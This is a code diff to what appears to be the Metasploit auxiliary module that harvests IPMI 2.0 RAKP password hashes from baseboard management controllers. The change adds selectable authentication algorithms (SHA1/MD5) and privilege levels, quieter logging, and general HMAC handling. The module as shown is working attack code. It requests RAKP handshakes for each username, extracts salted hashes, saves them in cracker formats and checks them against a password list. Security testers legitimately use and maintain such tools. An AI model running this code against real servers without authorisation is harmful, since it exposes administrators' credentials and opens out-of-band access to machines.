@@ -43,7 +43,9 @@ class MetasploitModule < Msf::Auxiliary
         OptString.new('OUTPUT_JOHN_FILE', [false, "Save captured password hashes in john the ripper format"]),
         OptBool.new('CRACK_COMMON', [true, "Automatically crack common passwords as they are obtained", true]),
         OptInt.new('SESSION_RETRY_DELAY', [true, "Delay between session retries in seconds", 5]),
-        OptInt.new('SESSION_MAX_ATTEMPTS', [true, "Maximum number of session retries, required on certain BMCs (HP iLO 4, etc)", 5])
+        OptInt.new('SESSION_MAX_ATTEMPTS', [true, "Maximum number of session retries, required on certain BMCs (HP iLO 4, etc)", 5]),
+        OptEnum.new('AUTHENTICATION_ALGORITHM', [true, "RAKP autentication algorithm to use.", :SHA1, Rex::Proto::IPMI::AUTHENTICATION_ALGORITHMS.keys.collect { |k| k.to_s }]),
+        OptEnum.new('PRIVILEGE_LEVEL', [true, "RAKP user privilege level.", :ANY, Rex::Proto::IPMI::PRIVILEGE_LEVELS.keys.collect { |k| k.to_s }])
       ]
     )
   end
@@ -53,6 +55,10 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def ipmi_status(msg)
+    print_status("#{rhost}:#{rport} - IPMI - #{msg}")
+  end
+
+  def ipmi_verbose(msg)
     vprint_status("#{rhost}:#{rport} - IPMI - #{msg}")
   end
 
@@ -65,7 +71,7 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def run_host(ip)
-    ipmi_status("Sending IPMI probes")
+    ipmi_verbose("Sending IPMI probes")
 
     usernames = []
     passwords = []
@@ -97,11 +103,14 @@ class MetasploitModule < Msf::Auxiliary
     reported_vuln = false
     session_succeeded = false
 
+    authentication_algorithm = datastore['AUTHENTICATION_ALGORITHM'].to_sym
+    privilege_level = datastore['PRIVILEGE_LEVEL'].to_sym
+
     usernames.each do |username|
       console_session_id = Rex::Text.rand_text(4)
       console_random_id = Rex::Text.rand_text(16)
 
-      ipmi_status("Trying username '#{username}'...")
+      ipmi_verbose("Trying username '#{username}'...")
 
       rakp = nil
       sess = nil
@@ -111,50 +120,51 @@ class MetasploitModule < Msf::Auxiliary
       1.upto(max_session_attempts) do |attempt|
         r = nil
         1.upto(3) do
-          udp_send(Rex::Proto::IPMI::Utils.create_ipmi_session_open_request(console_session_id))
+          udp_send(Rex::Proto::IPMI::Utils.create_ipmi_open_session_request(console_session_id, authentication_algorithm))
           r = udp_recv(5.0)
           break if r
         end
 
         unless r
-          ipmi_status("No response to IPMI open session request")
+          ipmi_verbose("No response to IPMI open session request")
           rakp = nil
           break
         end
 
         sess = process_opensession_reply(*r)
         unless sess
-          ipmi_status("Could not understand the response to the open session request")
+          ipmi_verbose("Could not understand the response to the open session request")
           rakp = nil
           break
         end
 
         if sess.data.length < 8
-          ipmi_status("Refused IPMI open session request, waiting #{delay_value} seconds")
+          ipmi_verbose("Refused IPMI open session request, waiting #{delay_value} seconds")
           rakp = nil
           sleep(delay_value) if session_succeeded
           next # break
         end
 
+        ipmi_verbose('Session succeeded')
         session_succeeded = true
 
         sess_data = Rex::Proto::IPMI::Session_Data.new.read(sess.data)
 
         r = nil
         1.upto(3) do
-          udp_send(Rex::Proto::IPMI::Utils.create_ipmi_rakp_1(sess_data.bmc_session_id, console_random_id, username))
+          udp_send(Rex::Proto::IPMI::Utils.create_ipmi_rakp_1(sess_data.bmc_session_id, console_random_id, username, privilege_level))
           r = udp_recv(5.0)
           break if r
         end
 
         unless r
-          ipmi_status("No response to RAKP1 message")
+          ipmi_verbose("No response to RAKP1 message")
           next
         end
 
         rakp = process_rakp1_reply(*r)
         unless rakp
-          ipmi_status("Could not understand the response to the RAKP1 request")
+          ipmi_error("Could not understand the response to the RAKP1 request")
           rakp = nil
           break
         end
@@ -180,7 +190,9 @@ class MetasploitModule < Msf::Auxiliary
         end
 
         # Check if there is hash data
-        if rakp.data.length < 56
+        # MD5 is 16 bytes instead of 20 for SHA1
+        if rakp.data.length < 56-4
+          ipmi_error("Not enough hash data for username #{username}")
           rakp = nil
           break
         end
@@ -189,12 +201,15 @@ class MetasploitModule < Msf::Auxiliary
         break
       end
 
+      # Stop attempting users if we didnt even get a valid connection
+      break if !session_succeeded
+
       # Skip to the next user if we didnt get a valid response
       next if !rakp
 
       # Calculate the salt used in the hmac-sha1 hash
       rakp_data = Rex::Proto::IPMI::RAKP2_Data.new.read(rakp.data)
-      hmac_buffer = Rex::Proto::IPMI::Utils.create_rakp_hmac_sha1_salt(
+      hmac_buffer = Rex::Proto::IPMI::Utils.create_rakp_hmac_salt(
         console_session_id,
         sess_data.bmc_session_id,
         console_random_id,
@@ -205,19 +220,19 @@ class MetasploitModule < Msf::Auxiliary
       )
 
       sha1_salt = hmac_buffer.unpack("H*")[0]
-      sha1_hash = rakp_data.hmac_sha1.unpack("H*")[0]
+      hash = rakp_data.keac.unpack("H*")[0]
 
-      if sha1_hash == "0000000000000000000000000000000000000000"
+      if hash == "0000000000000000000000000000000000000000"
         ipmi_error("Returned a bogus SHA1 hash for username #{username}")
         next
       end
 
-      ipmi_good("Hash found: #{username}:#{sha1_salt}:#{sha1_hash}")
+      ipmi_good("Hash found: #{username}:#{sha1_salt}:#{hash}")
 
-      write_output_files(rhost, username, sha1_salt, sha1_hash)
+      write_output_files(rhost, username, sha1_salt, hash)
 
       # Write the rakp hash to the database
-      hash = "#{rhost} #{username}:$rakp$#{sha1_salt}$#{sha1_hash}"
+      hash = "#{rhost} #{username}:$rakp$#{sha1_salt}$#{hash}"
       core_id = report_hash(username, hash)
       # Write the vulnerability to the database
       unless reported_vuln
@@ -227,7 +242,7 @@ class MetasploitModule < Msf::Auxiliary
           :proto => 'udp',
           :sname => 'ipmi',
           :name => 'IPMI 2.0 RMCP+ Authentication Password Hash Exposure',
-          :info => "Obtained password hash for user #{username}: #{sha1_salt}:#{sha1_hash}",
+          :info => "Obtained password hash for user #{username}: #{sha1_salt}:#{hash}",
           :refs => self.references
         )
         reported_vuln = true
@@ -239,7 +254,7 @@ class MetasploitModule < Msf::Auxiliary
       passwords.uniq.each do |pass|
         pass = pass.strip
         next unless pass.length > 0
-        next unless Rex::Proto::IPMI::Utils.verify_rakp_hmac_sha1(hmac_buffer, rakp_data.hmac_sha1, pass)
+        next unless Rex::Proto::IPMI::Utils.verify_rakp_hmac(hmac_buffer, rakp_data.keac, pass, authentication_algorithm)
 
         ipmi_good("Hash for user '#{username}' matches password '#{pass}'")
 
@@ -247,6 +262,10 @@ class MetasploitModule < Msf::Auxiliary
         report_cracked_cred(username, pass, core_id)
         break
       end
+    end
+
+    if session_succeeded && !reported_vuln
+      ipmi_status("IPMI is up, but no username matched")
     end
   end
 
